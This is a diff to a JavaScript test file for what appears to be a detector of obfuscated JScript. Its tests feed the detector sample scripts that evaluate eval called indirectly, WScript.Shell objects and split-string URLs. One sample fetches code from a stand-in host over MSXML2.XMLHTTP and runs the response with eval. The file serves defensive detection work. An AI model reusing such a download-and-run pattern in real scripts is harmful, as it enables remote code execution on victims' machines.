@@ -967,10 +967,10 @@ test('names: a versioned ProgID, eval as a value (`(0, eval)`, `this["eval"]`)',
   assert.equal(run("var x = new ActiveXObject('MSXML2.XMLHTTP.6.0'); x.open('GET', 'http://dl.example.invalid/next', false); x.send(); eval(x.responseText);").said.length, 1);
   assert.equal(run(XHR + '(0, eval)(x.responseText);').said[0], 'the answer to GET http://dl.example.invalid/next is run as code (eval)');
   assert.equal(run(XHR + 'this["eval"](x.responseText);').said[0], 'the answer to GET http://dl.example.invalid/next is run as code (eval)');
-  // (`eval` as a value is the model's evaluation's: it adds the layer
-  // where it runs, after a host object here.)
+  // (`eval` as a value is the second evaluation's: it runs where the
+  // first reads `eval` so, and adds the layer.)
   assert.deepEqual(modelLayers('var r = (0, eval)("1 + 1"); var t = typeof eval;'), ['1 + 1']);
-  assert.deepEqual(run('new ActiveXObject("WScript.Shell"); var r = (0, eval)("1 + 1");').r.layers.map(l => l.text || l.code), ['1 + 1']);
+  assert.deepEqual(run('var r = (0, eval)("1 + 1");').r.layers.map(l => l.text || l.code), ['1 + 1']);
 });
 
 test('a program that is one of a few paths is shown as it is known; the file it is handed is named', () => {
@@ -1291,12 +1291,21 @@ test('two evaluations: the second runs on what the first left of the budget, giv
   assert.equal(on.b.mem, off.b.mem);
   // Nothing of the host model met: the second does not run, and spends
   // nothing.
-  const quiet = 'var a = "ht" + "tp://marker.example.invalid/"; document.title = a; var e = (0, eval)("1 + 1");';
+  const quiet = 'var a = "ht" + "tp://marker.example.invalid/"; document.title = a; var e = eval("1 + 1");';
   const q = run(quiet), q0 = run(quiet, { model: false });
   assert.equal(q.r.model.skipped, true);
   assert.equal(q.r.model.ran, false);
   assert.equal(q.b.steps, q0.b.steps);
   assert.deepEqual(q.r.layers, q0.r.layers);
+  // `eval` read as a value is the second's to run: it runs, and adds the
+  // layer after the first's.
+  for (const t of ['var e = (0, eval)("var u = 1;");', 'var f = eval; f("var u = 1;");', 'var k = "ev"; this[k + "al"]("var u = 1;");']) {
+    const v = run(t), v0 = run(t, { model: false });
+    assert.equal(v.r.model.ran, true, t);
+    assert.deepEqual(v0.r.layers, [], t);
+    assert.deepEqual(v.r.layers.map(l => l.code), ['var u = 1;'], t);
+    assert.equal(v.r.text, v0.r.text, t);
+  }
   // A page's `onload` handler is the model's too.
   assert.equal(run('function go() { var a = 1; } window.onload = go;', { page: true }).r.model.ran, true);
   assert.equal(run('function go() { var a = 1; } window.onload = go;').r.model.skipped, true);
@@ -1334,6 +1343,7 @@ test('two evaluations: the second runs on what the first left of the budget, giv
     const d2 = new L.EncodedContentDetector();
     d2._ownScriptEvalBudget = SE.makeBudget({ maxSteps: b1.steps + k });
     const c = d2._findJScriptObfuscationCandidates(src, { formatTag: 'js' });
+    // (The candidate is kept for what its Evaluation facts say.)
     if (c.length && c[0].stopped === null && c[0].model && c[0].model.stopped) { noted = plain(d2._ownScriptEvalBudget.notes || []); break; }
   }
   assert.ok(noted && noted.some(n => /did not follow all this script does/.test(n.what) && /step budget/.test(n.why)), JSON.stringify(noted));
